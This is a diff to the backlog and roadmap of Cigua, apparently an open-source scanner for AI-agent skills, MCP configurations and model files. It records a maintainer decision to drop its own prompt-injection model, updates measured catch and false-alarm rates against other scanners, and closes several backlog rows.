@@ -3,6 +3,49 @@
 Defects found while building, with enough context to pick them up. Started
 2026-12-03; rated and split by kind on 2026-12-17.
 
+## Direction (maintainer, 2026-12-28)
+
+This section orders everything below it. Where an older section says
+otherwise, this one holds.
+
+**What Cigua is.** An open-source supply-chain scanner for AI agents: one
+command and one CI gate that read agent skills, agent and MCP configuration,
+and model files before they are installed or deployed. The runtime guard,
+agent flow control, the console and the operator stay in the repository as
+previews of where it goes next.
+
+**Cigua trains and ships no model of its own.** The prompt-injection model
+of `cigua-models` is removed from the plugin, the plugin index, the chart and
+the docs. `ml-detectors` runs the two third-party models it already ran (the
+0.3.0 behaviour), and anyone can still mount another model, which the
+evidence report labels as a bring-your-own build. Reasons: one maintainer, no
+budget for training, and the measurements: with Cigua's model the ensemble
+flags 15.5% of 168 short benign prompts, without it 10.7%; it raises recall on
+one external suite (deepset-pi, 0.48 to 0.83) and on no other. The rows that
+needed training or weights are closed as not offered (CHANGELOG, 2026-12-28).
+
+**Three priorities, in this order.** Rules only, written from development
+data, each judged later by one frozen round on data nobody tuned on.
+
+| Order | Priority | Where it stands | What "good" means | Worked through |
+|---|---|---|---|---|
+| 1 | **Instruction-only skill attacks** | Since the frozen round of 2026-12-29 Cigua catches 237 of 472 (50%) on a third look at the held-out half; Cisco's skill-scanner 10% to 11%, agent-audit 3%, SkillSpector's high findings 34% ([report](../bench/reports/2026-12-29-malskillbench-round-3.md)). Open: the same on a benchmark from another source | Cigua leads on catch rate here, with the safe-skill false-alarm rate unchanged | Roadmap row B688 (branch `backlog/skill-instructions`) |
+| 2 | **The wild-attack gap, with false alarms kept lowest** | After fix round 4 ([report](../bench/reports/2026-12-29-malskillbench-round-4.md)): 61 of 110 wild malicious skills caught (Cisco 68 to 69, agent-audit 61); generated attacks 66.1% (Cisco 46.8% to 49.8%, agent-audit 55.5%); harm in code 71% (Cisco 60% to 65%, agent-audit 79%); safe skills flagged 4.5%, the lowest of the three. Those figures are of the rules of round 4. Fix round 5 ([report](../bench/reports/2026-12-29-malskillbench-round-5.md)) removed six exemptions that only helped the benchmark (safe skills of the development half flagged: 101 of 1,962, 55 before) and was not scored on the held-out half; 25 of 559 published skills no rule had seen fail the gate (4.5%), 14 of them false alarms | As good as Cisco on wild attacks and still the fewest false alarms | B667 |
+| 3 | **Short-prompt false alarms in the guard** | **Reached 2026-12-30:** ml-detectors 0.7.0 flags 5 of 2,690 ordinary short messages (0.2%) in three sets nobody had read; the target was 1% ([report](../bench/reports/2026-12-30-short-prompt-models.md)) | The runtime preview is usable on ordinary short messages, with the recall cost measured | B245 (what is left: tool results) |
+
+**Where Cigua does not compete today, and what is done about each**
+
+| Weak spot | Measured | Plan |
+|---|---|---|
+| Catch rate on malicious skills against agent-audit | Ahead on all generated attacks since 2026-12-29 (66.1% against 55.5%, fourth look), at a third of agent-audit's false alarms (4.5% against 15.1%, with the rules of fix round 4); behind where the harm is in code (71% against 79%) | Priorities 1 and 2. The claim to reach is "as many caught, fewer false alarms", not the highest catch rate at any cost |
+| Wild attacks against Cisco's skill-scanner | 55.5% against 61.8% to 62.7% (fourth look, within chance) | Priority 2: rules for behaviour classes, not for one campaign's names, since the campaign rules did not carry over to held-out data |
+| Prompt-injection detection quality | Whatever the two third-party models give: recall 0.48 on deepset-pi, 0.94 on jailbreak-cls, 0.96 on gandalf, 0.89 on prompt-injections-v2 | Score newer open models with Bench when they appear and swap one in when it beats the pair and its licence allows. No training |
+| Breadth and support against commercial platforms | One maintainer | Not contested. The release is the scanner and the gate; everything else is labelled preview, and what is not offered is written down |
+
+**Not offered.** A model trained by Cigua, its weights, a retraining cycle,
+scorecards of paid cloud guardrails, and paid judges. The `cigua-models`
+repository stays private and is not part of any release.
+
 ## Goals (maintainer, 2026-12-22)
 
 Four goals, in this order. The areas, release plans and rows below are the
@@ -10,10 +53,10 @@ work that reaches them; this table says which.
 
 | Goal | Shown by | Worked through | Waits on |
 |---|---|---|---|
-| **1. The v0.1 scanner claims are measurable** | Fewer false alarms on new safe files, the skill-script risks that are known caught, and every file a scan could not read named | B681 (done 2026-12-22: in the fourth round the TorchScript source and the three names no longer flag, 17 fewer false alarms and none new), B685, B686, B682 (a fifth set of model files, picked before the fixes); B669 (done 2026-12-22: scored once on the MalSkillBench held-out half, 28.8% of generated attacks caught against 17.3% before and 46.8% for Cisco), B684, B683, B667 (the held-out half again, published skills, SkillTrustBench); B673 (done 2026-12-22: CG-SC-011 names the files no scanner reads); the v0.1 item "At most 1 in 100 safe files" | Nothing outside the project |
-| **2. Flow control is proven** | Unauthorized calls a model makes are stopped while legitimate tasks still finish, on live models | The evaluation track (local runs, then one rented GPU, then the test split); "Live models"; B643, B644 | A second reviewer before the test split; renting the GPU |
-| **3. The integrated path runs on a real cluster** | Envoy ext_proc, the information-flow state and tool enforcement end to end on kind, then a cloud cluster | B301, B529, B239, B289, B290 and the other rows that wait on a cluster or Docker | Docker with enough memory on the maintainer's machine |
-| **4. It is easy to adopt and to reproduce** | A clean install, a clear policy setup, published results, people outside the project who use it and rerun a table | The v0.1 items: the clean-machine install test, the Action from another repository, the public repository and the tag; "Reproduced by someone else" | The decision to make the repository public (B287) |
+| **1. The v0.1 scanner claims are measurable** | Fewer false alarms on new safe files, the skill-script risks that are known caught, and every file a scan could not read named | B681 (done 2026-12-22: in the fourth round the TorchScript source and the three names no longer flag, 17 fewer false alarms and none new), B685 and B686 (done 2026-12-29: both hold on new files), B689 (done 2026-12-29: held in the seventh round, 28 files of 27 publishers), B682 (seventh round: 4 of 1,049 new templates flagged, one of them an attack); B669 (done 2026-12-22: scored once on the MalSkillBench held-out half, 28.8% of generated attacks caught against 17.3% before and 46.8% for Cisco), B684, B683 (done 2026-12-29: scored in the frozen third round, harm in code 589 of 975 against 580 before; fix round 4, scored the same day, takes it to 689), B667 (the held-out half again, published skills, SkillTrustBench); B673 (done 2026-12-22: CG-SC-011 names the files no scanner reads); the v0.1 item "At most 1 in 100 safe files" | Nothing outside the project |
+| **2. Flow control is proven** | Unauthorized calls a model makes are stopped while legitimate tasks still finish, on live models | The evaluation track (local runs, then one rented GPU, then the test split); "Live models" | A second reviewer before the test split; renting the GPU |
+| **3. The integrated path runs on a real cluster** | Envoy ext_proc, the information-flow state and tool enforcement end to end on kind, then a cloud cluster | The rows that wait on a cluster or Docker | A machine with enough memory for Docker |
+| **4. It is easy to adopt and to reproduce** | A clean install, a clear policy setup, published results, people outside the project who use it and rerun a table, and Cigua entered in outside benchmarks once it has improved significantly on them | The v0.1 items: the clean-machine install test, the Action from another repository, the public repository and the tag; "Reproduced by someone else"; the launch goal "Outside benchmarks" below | The decision to make the repository public (B287); each submission is the maintainer's |
 
 ## Focus: four areas (2026-12-19)
 
@@ -24,18 +67,23 @@ Numbers marked *proposed* are targets the maintainer has not confirmed.
 
 | Area | Where it stands | What "good" means here |
 |---|---|---|
-| **1. Scanning** of model files and agent tooling | On files Cigua was not developed on ([report](../bench/reports/2026-12-20-fresh-model-files.md)): 52 of 56 malicious model repositories caught (modelscan 55, picklescan 44, which reads pickles only), 44 of 44 where the attack is in a pickle (picklescan 44, modelscan 43), and 8 of 245 safe pickles flagged (the other two none). After the fixes, 12 of 1,042 new safe files flagged (1.2%; picklescan and modelscan 3; [second round](../bench/reports/2026-12-20-fresh-model-files-round-2.md)). On the files it was fixed on: 111 of 111 malicious pickles, 1 of 230 safe files. The MCP and skill checks are measured beside other scanners ([configurations and skills](../bench/reports/2026-12-19-agent-config-comparison.md), [tool descriptions](../bench/reports/2026-12-19-mcp-tool-descriptions.md)); on MalSkillBench's held-out half the skill check fixed for B669 catches 28.8% of the generated attacks against 47% to 56% for Cisco's skill-scanner and agent-audit, and flags 6.5% of safe skills against 9.0% and 15.1% ([report](../bench/reports/2026-12-22-malskillbench-b669.md); the gap left is in code, B684) | At most 1 in 100 safe files fails, no attack lost, and the MCP and skill checks are measured beside another scanner |
+| **1. Scanning** of model files and agent tooling | On files Cigua was not developed on ([report](../bench/reports/2026-12-20-fresh-model-files.md)): 52 of 56 malicious model repositories caught (modelscan 55, picklescan 44, which reads pickles only), 44 of 44 where the attack is in a pickle (picklescan 44, modelscan 43), and 8 of 245 safe pickles flagged (the other two none). After the fixes, 12 of 1,042 new safe files flagged (1.2%; picklescan and modelscan 3; [second round](../bench/reports/2026-12-20-fresh-model-files-round-2.md)); in the newest, 16 of 3,394 (0.5%; picklescan 9, modelscan 8; [seventh round](../bench/reports/2026-12-29-fresh-model-files-round-7.md)); and 28 of 28 further malicious repositories caught (modelscan 28, picklescan 25; [sixth round](../bench/reports/2026-12-29-fresh-model-files-round-6.md)). On the files it was fixed on: 111 of 111 malicious pickles, 1 of 230 safe files. The MCP and skill checks are measured beside other scanners ([configurations and skills](../bench/reports/2026-12-19-agent-config-comparison.md), [tool descriptions](../bench/reports/2026-12-19-mcp-tool-descriptions.md)); on MalSkillBench's held-out half the skill check fixed for B669 catches 28.8% of the generated attacks against 47% to 56% for Cisco's skill-scanner and agent-audit, and flags 6.5% of safe skills against 9.0% and 15.1% ([report](../bench/reports/2026-12-22-malskillbench-b669.md); the gap left is in code, B684) | At most 1 in 100 safe files fails, no attack lost, and the MCP and skill checks are measured beside another scanner |
 | **2. Agent flow control**: rules on tool calls, whatever the model | In the model-free AgentDojo replay of 2026-12-19 no sensitive attacker call ran in any of the four arms (208 ran with no guard). With nobody to approve, 28 of 48 legitimate tasks finish in the default mode and 32 in `explained` mode. With an approver who is always right, 48 of 48. With live Claude models ([report](../bench/reports/2026-12-19-agentdojo-claude.md)): 22 to 25 of 48 with nobody to approve, 36 to 41 with somebody, 39 and 45 with no guard; the attacks did not work on them even without the guard | The same with live models, and at least 36 of 48 legitimate tasks finish with nobody to approve (*proposed*) |
 | **3. One policy** from the laptop to the cluster | The CLI, the CI gate and the guard read the same `SecurityProfile` file. Since 2026-12-20 one test gives ten profiles to scan, CI, attest with admit, and the guard, and compares the answers; the differences that stay are in [one-policy.md](one-policy.md). Kyverno on a cluster is tested with one profile | One test does, and every difference between stages is either fixed or documented |
-| **4. Inventory** of what a repository, a machine and a cluster use | Lists MCP servers, skills, model files and AI packages. Since 2026-12-20 it lists the models that code, container files, configuration and CI name: 51 of 52 on the ten repositories it was written on, 203 of 522 (39%) on six it had not seen, with 66 of 269 listed names unlabelled, 53 of them datasets ([report](../bench/reports/2026-12-20-models-named-in-code.md), B670, B671); since 2026-12-19 it says which files it did not read | Every AI asset a repository names in text is listed with its file, or the output says what was not read; at least 9 in 10 of a hand-made list on the 20 repositories already scanned (*proposed*) |
+| **4. Inventory** of what a repository, a machine and a cluster use | Lists MCP servers, skills, model files and AI packages. Since 2026-12-20 it lists the models that code, container files, configuration and CI name: 51 of 52 on the ten repositories it was written on, 203 of 522 (39%) on six it had not seen, with 66 of 269 listed names unlabelled, 53 of them datasets ([report](../bench/reports/2026-12-20-models-named-in-code.md)); 183 of 228 (80%) on six more, with 2 of 202 names unlabelled ([report](../bench/reports/2026-12-28-models-named-in-code-third-set.md)); since 2026-12-19 it says which files it did not read | Every AI asset a repository names in text is listed with its file, or the output says what was not read; at least 9 in 10 of a hand-made list on the 20 repositories already scanned (*proposed*) |
 
 **What is worked.** Rows and features in these areas, in the order of the
 release plans below. Outside them only a row rated high is taken, whatever
 its area. Medium and low rows there wait, and no new feature starts.
 
-**What is kept working, not grown:** the gateway, the runtime detectors and
-the prompt-injection model, red teaming, the console, compliance, vendor
-integrations and cloud posture. They get security fixes and dependency
+**What is kept working, not grown:** the gateway, the runtime detectors
+(third-party models; Cigua's own prompt-injection model was removed on
+2026-12-28, see Direction), red teaming, the console, compliance, vendor
+integrations and cloud posture. One exception since 2026-12-22, at the
+maintainer's request: the runtime guard is measured by a suite of 32 scenarios
+(`hack/eval/guard-suite/`, on its branch) beside LLM Guard, NeMo Guardrails and
+LlamaFirewall, and on two published prompt-injection benchmarks; the gaps that
+suite finds are worked, toward the launch goal "Outside benchmarks". They get security fixes and dependency
 updates, and their tests stay in CI. Cigua connects to the tools that lead
 there and does not compete with them.
 
@@ -50,8 +98,8 @@ Rewritten on 2026-12-18 around reachable technical goals. **v0.1 is a tool,
 not the platform:** the `cigua` CLI and the GitHub Action. They scan a
 repository's model files, MCP configurations and agent skills, fail CI on
 findings and upload the results to GitHub code scanning. Nothing is deployed.
-The next scanner slice will also cover coding-assistant hook declarations and
-the supported in-repository hook programs they reference (B675).
+Since 2026-12-28 they also read coding-assistant hooks and the shell, Python and
+Node programs of the repository that these name.
 
 **The rule for this list.** Every must-have is something the maintainer can
 finish alone and prove with a command, a green run or a committed file. What
@@ -67,7 +115,7 @@ stated as gaps of the preview.
 B659 was the one exception: `cigua inventory` and `cigua bom` are in the
 released command, so the note about what they do not read ships with it.
 
-**What v0.1 leads with** (maintainer, 2026-12-19). Most of what Cigua does
+**What v0.1 leads with** (maintainer, 2026-12-19; reordered 2026-12-28: claims 2 and 3 lead, and the agent guard of claim 1 is presented as a preview, see Direction; the skill-check numbers in claim 2 are superseded by the [second look of 2026-12-28](../bench/reports/2026-12-28-malskillbench-round-2.md): 47.2% of generated attacks, 50.9% of wild ones, 6.2% of safe skills flagged). Most of what Cigua does
 is free elsewhere, so the release is presented around three claims, in this
 order, and the rest stays out of the first screen of the README:
 
@@ -113,8 +161,6 @@ are not release artifacts of v0.1 (maintainer to confirm).
 
 *1. The scanner is correct on what is known*
 
-- [ ] **Coding-assistant hooks are scanned through to their referenced source (B675).** Resolve statically named hook programs inside the scanned repository; inspect supported shell, Python and Node sources for unsafe flows from hook JSON into shell or interpreter execution and for fail-open malformed-input paths. Do not execute hook programs during the scan. Report external, dynamic or unresolved hook commands as uninspected coverage, and add malicious and benign fixtures. Keep a static risk finding distinct from a dynamically confirmed exploit.
-
 *2. It builds and passes everywhere it is tested*
 
 *3. A release can be made and installed*
@@ -124,9 +170,14 @@ are not release artifacts of v0.1 (maintainer to confirm).
   README, then `cigua scan` on a repository that is not this one, and get the
   documented exit codes. It replaces "someone else tries it" with a check
   that can be rerun. macOS and Windows are tried once by hand and the result
-  is recorded. The script is `hack/e2e/clean-install.sh` (2026-12-19); its
-  scan checks pass against a local build, and the install itself needs a
-  public release. Proof: the script's run against the first pre-release tag.
+  is recorded. Two scripts: `hack/e2e/clean-install.sh` (2026-12-19) installs
+  a published release and needs a public repository; `hack/e2e/install-snapshot.sh`
+  (`make e2e-install`, 2026-12-22) rehearses it before any release, on a
+  GoReleaser snapshot served from a local HTTPS server, in Debian and Alpine
+  containers, on the signed path (a test key) and the checksum-only path, with
+  the installer's refusals and a machine without python3. `make e2e-install`
+  passed on 2026-12-29 in both containers, on an Ubuntu 24.04 machine. Proof still
+  missing: `clean-install.sh` against the first pre-release tag.
 - [ ] **The Action works from another repository.** A second repository of
   the maintainer's uses the Action at the release ref, fails on a planted
   finding and uploads SARIF. Proof: that repository's run.
@@ -168,7 +219,23 @@ that is not yet shown.
   `torch.jit._pickle.restore_type_tag` called with a type string, 8 files
   hold other scikit-learn and Keras names that are not on the safe list, and 4
   templates that walk a tool's `$ref` schema or look up a table of
-  non-literal strings still fail closed. The item stays open. On 2026-12-19 it looked done, on the files the fixes were made for:
+  non-literal strings still fail closed. A fifth set ([fifth round](../bench/reports/2026-12-28-fresh-model-files-round-5.md),
+  scored once on 2026-12-28), drawn as the second and third, has 12 of 1,094
+  flagged (1.1%, interval 0.6 to 1.9; picklescan 6, modelscan 5), no lower than
+  before (p = 0.86); without 3 test attacks it is 9 of 1,091 (0.8%, interval
+  0.4 to 1.6). A sixth set ([sixth round](../bench/reports/2026-12-29-fresh-model-files-round-6.md),
+  scored once on 2026-12-29) has 5 of 1,126 flagged (0.4%, interval 0.2 to
+  1.0; picklescan 0, modelscan 1), lower than the three before together (p =
+  0.034): the point estimate meets the aim, the upper limit just misses it.
+  A seventh set ([seventh round](../bench/reports/2026-12-29-fresh-model-files-round-7.md),
+  scored once on 2026-12-29) has 16 of 3,394 flagged (0.5%, interval 0.3 to
+  0.8; picklescan 9, modelscan 8), 14 of 3,391 without three attacks (0.41%,
+  interval 0.25 to 0.69). An eighth set ([eighth round](../bench/reports/2026-12-30-fresh-model-files-round-8.md),
+  scored once on 2026-12-30) has 9 of 3,287 flagged (0.27%, interval 0.14 to
+  0.52; picklescan 9, modelscan 9), 7 of 3,285 without two attacks (0.21%).
+  The point estimate meets the maintainer's bar of 0.3% by one file and the
+  upper limit does not; whether that closes the item is the maintainer's to
+  say. On 2026-12-19 it looked done, on the files the fixes were made for:
   1 of 230 (0.4%), the file picklescan and modelscan flag too. The scanner
   follows `torch.storage._load_from_bytes` into a bytes literal and reads
   it as `torch.load` does; it stays critical on anything it cannot follow.
@@ -187,7 +254,7 @@ that is not yet shown.
   malicious ones caught and 34 of 545 harmless ones flagged, against 65 and 22
   for Cisco's skill-scanner with rules only. After the fixes every file of a
   skill is read, and 79 of 2,687 published skills not seen before fail the
-  gate, 2.9% against an aim of 1% (B667). On MalSkillBench
+  gate (2.9%; the newest count is 25 of 559, 4.5%, B667). On MalSkillBench
   ([report](../bench/reports/2026-12-20-malskillbench.md)), with the scanner
   from before the fixes: 577 of 3,214 generated and 87 of 193 wild malicious
   skills caught and 422 of 3,914 safe ones flagged, against 1,493, 111 and
@@ -236,6 +303,25 @@ alone)
   one posture rule, one alert channel), labelled `good first issue`, with the
   file to start in and the test to copy.
 - [ ] A second maintainer, ideally from a project Cigua wraps (B287).
+- [ ] **Outside benchmarks** (maintainer, 2026-12-22): once Cigua has improved
+  significantly on a benchmark, enter it there. The maintainer decides each
+  entry: it goes out in their name, and the repository must be public first.
+  *Proposed* bar: a gain over Cigua's own first frozen score on held-out cases
+  that exact McNemar finds significant (p < 0.05), and a result at least that of
+  the best open-source entry on the benchmark's own metric.
+  - SkillTrustBench (Tencent): the top three, macro F1 above 0.576 (third) or
+    0.614 (second) on the sealed set, scored once.
+  - buried-injections (indirect injection in AgentDojo tool output, entered by
+    pull request): more of the 629 attacks caught than the best entry with at
+    most 2 of 97 false alarms (jailbreak-detector-large, 319), on the default
+    wrapper and on average over the five others of its pinned commit.
+  - Bastion Soft's prompt-injection leaderboard (Hugging Face classifiers,
+    vendor-run): only if Cigua's detector fits its harness; false alarms on real
+    traffic at most 5% and indirect F1 above every open-source entry.
+  - A later round of an independent lab's AI-firewall test (invited vendors,
+    products generally available): the guard suite's held-out score at least
+    the best open-source peer's in each of its four groups, and no more false
+    alarms.
 
 **The release after v0.1: flow control proven, and an inventory that can be
 trusted.** They touch different code, so they can be worked side by side.
@@ -425,8 +511,10 @@ reported upstream; one person outside who reruns a table.
   [protocol](../hack/eval/agentdojo/PREREGISTRATION.md) asks for, beside the
   published numbers of other defences. It needs model keys and a second
   reviewer of the tool classes. Proof: a report in `bench/reports/`.
-- [ ] **Shell tool calls:** B643 (attack commands that now pass) and B644
-  (ordinary pipelines that are blocked).
+- [x] **Shell tool calls:** the CRS command rules are skipped in a tool
+  call's command argument (coraza-crs 0.7.0); 23 of 284 ordinary shell calls
+  stay blocked, 8 of them by the SQL, request forgery and script rules kept
+  for tools that are not a shell.
 
 Added on 2026-12-19: what turns a good result into something people use. A
 benchmark number makes people look; setup time and blocked work decide
@@ -495,7 +583,7 @@ whether they stay.
 - [ ] The upgrade e2e runs from a release (B38).
 - [ ] The published builtins-seed scorecards are refreshed (B420).
 
-**Waiting, outside the focus:** B648, the prompt-injection model and
+**Waiting, outside the focus:** the prompt-injection model and
 the live vendor tests ([plan](live-testing-and-training.md)).
 
 **v0.1 ships without** (none of these blocks a scanning release, and each
@@ -506,11 +594,12 @@ stays stated in the README until it is done)
   an end-to-end run on a cluster.
 - Any run against a live vendor: SIEM pipelines, cloud guardrails and cloud
   posture are tested against fakes (B30, B32, B353).
-- The prompt-injection model: not published, and its false-positive target
-  cannot be tested until the benign suite is larger (roadmap row B632).
+- A prompt-injection model of Cigua's own: removed on 2026-12-28 and not
+  offered. The guard's prompt-injection detection is two third-party models,
+  a preview, with its short-prompt false alarms worked as priority 3.
 - External review: no audit, OpenSSF Scorecard or second maintainer until
   the repository is public (B287, B288).
-- The later decision rows (B356, B535, B543, B140) and console/policy
+- Console/policy
   lifecycle work (roadmap rows B618 to B624 and B638 to B640): guided policy
   authoring, preview, behavior scenarios, safe provenance, and rollout status.
 
@@ -553,7 +642,7 @@ twice, a new row rated low, or a batch that names a closed row.
 reason. The row is deleted here and the change is recorded in
 `CHANGELOG.md`; finished items of the lists above are deleted the same way
 (since 2026-12-20; git history holds the earlier "Closed on" paragraphs).
-The next free row number is B690.
+The next free row number is B694.
 
 **Who fixes what.** A prompt with a high row runs on the strongest model,
 for the fix as well as the audit: the audits of 2026-12-11 and 2026-12-17
@@ -589,86 +678,34 @@ whole suite runs in CI on every push, and here before a push.
 **Batches**, three or four rows per prompt with a high row, six without. The
 first four are the [focus](#focus-four-areas-2026-12-19):
 
-1. Scanning: B378, B514.
-2. Agent flow control: B643, B644.
+1. Scanning: none open.
+2. Agent flow control: none open.
 3. One policy: none open.
-4. Inventory: B379.
+4. Inventory: none open.
 
 Outside the focus, taken only for a high row (none is open there):
 
-5. Guard and detection quality: B656, B11, B421, B436, B497.
-6. Findings, release and CI: B540, B429, B443, B556.
-7. Kubernetes and operations: B349, B368.
-8. Docs and tests: B412, B433, B446, B520, B521, B538.
-9. Console: B315, B326.
+5. Guard and detection quality: none open.
+6. Findings, release and CI: none open.
+7. Kubernetes and operations: none open.
+8. Docs and tests: none open.
+9. Console: none open.
 
-## Code review cross-check (2026-12-18)
+## Prompt-injection model (removed 2026-12-28)
 
-Static review of the open rows against the current code. This records where the
-gap appears and flags rows whose implementation may have caught up; it does not
-close a row or replace its failure scenario and next step. No tests were run
-for this review. `go run ./hack/backlog stats` reports 1 high, 15 medium and
-22 low open rows; 13 `Area` and 73 `Needs` rows are held separately and are not
-all code defects.
-
-Since this review was written, the batch of 2026-12-18 closed B415, B418,
-B561, B625, B626, B549, B615, B616 and B617 (see the closed paragraphs below);
-their entries here describe the code before those fixes. B377 is closed too,
-and B565 is narrowed to one route (see its row).
-
-### High and medium rows
-
-- **B565** — [`scanner.py`](../plugins/pickle-scanner/scanner.py#L520): The evaluator folds many literal Jinja constructs, but an unmodeled computed value becomes unknown and can pass without CG-SC-001. Track values derived from literals separately from context values, then fail closed at dangerous sinks while preserving benign context subscripts.
-- **B377** — [`scanner.py`](../plugins/pickle-scanner/scanner.py#L1580): Archive members recurse through `scan_bytes`, but safetensors header checking is separate from that path. Hidden archive members can escape the header check.
-- **B415** — [`launch.go`](../core/app/launch.go#L672), [`pkgguard.go`](../core/app/pkgguard.go#L570): The runtime guard reads `argWith`; `Launch.Packages` does not. Static agent-config scanning and inventory can therefore miss `uvx --with`, `uv run --with` and create-command `-p` packages.
-- **B418** — [`launch.go`](../core/app/launch.go#L340), [`pkgguard.go`](../core/app/pkgguard.go#L471): `--index` is recognized as a source in part of the parser but is still read as an install by the general command parser. This can name the index URL as a package and lose source context for following packages.
-- **B561** — [`launch.go`](../core/app/launch.go#L70), [`shellwrites.go`](../core/app/shellwrites.go): Launch reading stops at 32 commands or four wrapper levels without reporting truncation, and misses shell branches, assignments and substitutions. The scanner can miss a launch and the inventory can appear complete when it is not.
-- **B625** — [`api.go`](../adapters/inbound/httpapi/api.go#L101), [`policy.go`](../internal/wiring/policy.go#L447): Unauthenticated `/readyz` returns detailed readiness data that includes policy deployment and reload state. Limit readiness output and expose operational detail through authenticated status. O1 is still marked as a recommendation, although B625 describes the endpoint choice as decided; reconcile that decision state.
-- **B626** — [`guard credentials.go`](../adapters/inbound/guard/credentials.go#L62), [`core credentials.go`](../core/app/credentials.go#L62): Sessionless requests use each request ID as the cache task key, so each request misses the cache and can exhaust the broker's mint rate limit. Use a stable sessionless key while continuing to check each grant.
-- **B549** — [`builtin.go`](../core/app/builtin.go#L45): Code safety runs on replies and tool calls, not tool results. Tool-result text is left to CRS, which the recorded measurements show misses some pipe-to-shell cases. Add the measured report-level tool-result path and session test.
-- **B616** — [`detector.go`](../plugins/coraza-detector/detector/detector.go#L139): The detector receives direction but does not pass it into inspection. CRS therefore blocks ordinary shell pipelines in tool calls. Make inspection direction-aware and add the three uncovered attack residuals from the row.
-- **B615** — [`agentflow_corpus.py`](../hack/bench/agentflow_corpus.py#L42), [`ci-gate.sh`](../hack/bench/ci-gate.sh#L75): The suite omits user turns assumed by its benign notes; the backlog measurement reports 10 of 19 benign holds against a baseline of 6. Prepend those turns and refresh the generated suite/version as described in the row.
-- **B617** — [`import.go`](../core/app/import.go#L116): SARIF imports can retain a claimed native catalog ID. Default untrusted imports to `CG-EXT-001` and preserve claimed IDs only with an explicit opt-in; keep imported source attribution distinct.
-
-### Low rows and stale-row checks
-
-- **B11, B378, B379, B514:** Training can leave no record after a crash; scanner corpus coverage is missing for newer checks; content-based inventory recognition costs about 3× on the Go module cache; Betterleaks is tested against a fixture rather than its real binary.
-- **B421, B436, B471, B497:** The Bench lacks examples for the named Unicode folds; cached-token pricing uses ordinary input pricing; the AgentDojo baseline predates later changes; PromQL is parsed but not evaluated against synthetic series.
-- **B443, B429, B433, B520, B556:** CEL rules lack in-process validation; Envoy Gateway and OPA pins are behind as recorded in the row; e2e scripts duplicate cluster/log/check helpers; bounded fan-out loops have inconsistent cancellation; the internal-package architecture rule is not enforced.
-- **B446, B349, B412, B521, B538:** Screenshots are stale; alert/runbook examples lack re-read-before-action guidance; ADR numbers have no reservation process; the proto comment omits the 64 KiB cap; threat-model rows omit the final verification column.
-- **B315, B326, B540:** The approver is embedded in the denial reason rather than a separate field; campaign error/version/plugin-target details are not surfaced; GitHub ranking may ignore result-level SARIF severity because its documentation places that property on rules.
-- **B368:** The requested per-pod audit-chain instructions already appear in [`compliance.md`](compliance.md#L159). This looks ready for closure by documenting that evidence in the row's closed paragraph.
-
-Do not close B368 solely from this static review: record the documentation
-evidence for B368 in the normal close-out entry.
-
-The Console section belongs to the console redesign.
-
-Opened on 2026-12-08 (console redesign, ADR-0052): B335 to B341, moved on 2026-12-18 to the [feature backlog](roadmap.md#feature-backlog), since none is a defect: B335, B336, B337, B339 and B341 are there; B338 is decided by B624 (the console writes nothing beyond approvals and feedback reviews) and B340 is B620.
-
-## Prompt-injection model (`cigua-models`, ADR-0017, ADR-0035)
-
-| # | Severity | Item | Why it matters | Next step |
-|---|---|---|---|---|
-| B11 | low | `train.py` writes `training.json` only on success | A crashed run leaves a model without its training record | Write the record after each saved epoch Reviewed on 2026-12-18: written but not committed or run. In the working tree of `cigua-models`, `train.py` writes `training.json` atomically at the start (`status: running`), after each epoch, at a step limit and on failure, and saves `training-state.pt` for `--resume`. It still records no data hash, git commit or lock hash, and `--resume` loads the checkpoint with `weights_only=False`. Close after it is committed and one run into a scratch `--out` shows the record at each stage; see B656 before running it. |
-| B656 | medium | A training or timing run overwrites the shipped model's record, and then its weights | `train.py` writes to `artifacts/cigua-pi-<base>` unless `--out` is given, which is the directory of the shipped v2 model. Since the uncommitted change of 2026-12-18 it writes `training.json` there as soon as it starts, so `make train`, or a timing run with `--limit-steps`, replaces v2's training record with `status: running`, and the first epoch that improves validation loss replaces `model.safetensors`. The repository has no remote and `artifacts/` is ignored, so nothing else holds v2. Found by reading the change; nothing was run | Give every run its own directory (a name with the date and the short commit, refusing a directory that already holds a model unless `--resume` names its checkpoint), and make promotion a separate copy step. Before any run: push `cigua-models` to a remote and copy `artifacts/` somewhere else |
+Cigua trains and ships no model of its own (see Direction). The rows that
+needed training or weights were closed as not offered, and what is left of
+the false alarms of the third-party models is B245.
 
 ## Console (ADR-0033, ADR-0052, [UX specification](console-ux-spec.md))
 
 | # | Severity | Item | Why it matters | Next step |
 |---|---|---|---|---|
-| B315 | low | The console sends the person's name inside the approval reason | `consoledata.Source.Decide` sends `"[console:" + user + "] " + reason` to the Scan API, so the reason is never blank there and the console keeps its own "a denial needs a reason" check (`console.go`) beside `app.ErrReasonRequired` | Send the console user as its own field (the Scan API records it beside the approver key) and drop the console's copy of the check |
-| B326 | low | The console and the compliance evidence miss newer campaign fields | `errored` and `library_version` (2026-12-07) are in campaign status and reports but not in the console or `adapters/outbound/evidence` (`CardRedTeam`); a campaign with `spec.targetPlugin` (B464) shows a blank target in the console and is not found by its plugin name | Add both columns, and show and search the plugin name where there is no target URL |
 
 ## Runtime guard
 
 | # | Severity | Item | Why it matters | Next step |
 |---|---|---|---|---|
-| B436 | low | Cache tokens are priced at the input price | Cost is an upper bound: cache reads are about 0.1x and writes about 1.25x on Anthropic and Bedrock | Price cache reads and writes from catalog prices |
-| B443 | low | CRD CEL rules have no in-process test | CEL rules are checked offline only by string match and on kind by e2e; the apiextensions-apiserver validator could run them in `go test` | Add it as a test-only import (`k8s.io/apiserver` and `cel-go` as indirect requires, maturity gate first) and cover every CEL rule |
-| B446 | low | Guide and README screenshots are out of date | `docs/assets/guides/01-coverage.png`, `05-redteam-run.png`, `05-redteam-gate.png` and `docs/assets/console-*.png` show old catalog counts, an old summary line or pages that have changed, while the guide text and its tests are current | Re-render them with the guides' scripts (headless Chrome). The console guide's own (`07-*.png`) were re-rendered with the redesign; `docs/assets/console-*.png` are made by hand and show 36 not measured (64 ids), so they are stale again |
-| B497 | low | The score-drift rule has no promtool test | Its PromQL was parsed but never evaluated against series | Add `promtool test rules` with synthetic series to the helm CI job (build time only) |
-| B521 | low | The proto comment for `grounding_context` does not state the 64 KiB cap | Since B508 detectors get at most 64 KiB of grounding per call with `grounding_truncated` set, but `contracts/proto` and the generated plugin-contract reference do not say so | Edit the comment in `contracts/proto`, then `make generate` and `make reference` |
 
 ## Pre-production review of Phase 11 (2026-12-03)
 
@@ -676,9 +713,6 @@ Deferred fixes, then problems noticed while fixing the review's findings and lef
 
